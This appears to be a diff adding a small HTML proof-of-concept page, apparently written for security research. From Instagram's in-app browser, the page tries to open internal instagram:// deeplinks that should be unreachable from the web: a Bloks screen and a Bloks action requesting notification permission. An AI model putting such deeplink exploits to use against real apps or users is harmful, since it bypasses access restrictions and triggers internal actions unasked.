@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IAB Deeplink Root Cause Repro</title>
+    <style>
+        body { font-family: -apple-system, sans-serif; padding: 20px; text-align: center; }
+        button { padding: 16px 32px; font-size: 18px; margin: 12px; display: block; width: 80%; margin-left: auto; margin-right: auto; }
+        .info { font-size: 14px; color: #666; margin-top: 20px; text-align: left; }
+    </style>
+</head>
+<body>
+    <h2>IAB Deeplink Root Cause Repro</h2>
+
+    <p>Each button below attempts to open an internal <code>instagram://</code> deeplink that is registered with <b>SameApp</b> access scope and should not be reachable from web content.</p>
+
+    <button onclick="testBloksScreen()">
+        Step 1: Open internal Bloks screen
+    </button>
+
+    <button onclick="testRunBloksAction()">
+        Step 2: Run Bloks action (notification permission)
+    </button>
+
+    <div class="info">
+        <p><b>Expected (vulnerable):</b> A dialog appears asking "This web page is trying to open an app outside of Instagram." Tapping "Open" executes the internal deeplink.</p>
+        <p><b>Expected (not vulnerable):</b> Nothing happens. The deeplink is silently blocked by the legacy scheme blocklist.</p>
+    </div>
+
+    <script>
+        function testBloksScreen() {
+            window.location.href = "instagram://bloks?app_id=com.instagram.shell.home";
+        }
+
+        function testRunBloksAction() {
+            var params = encodeURIComponent(JSON.stringify({}));
+            window.location.href = "instagram://run_bloks_action/?bloks_app_id=com.instagram.growth.notifications.request_notification_permission_action&params=" + params;
+        }
+    </script>
+</body>
+</html>
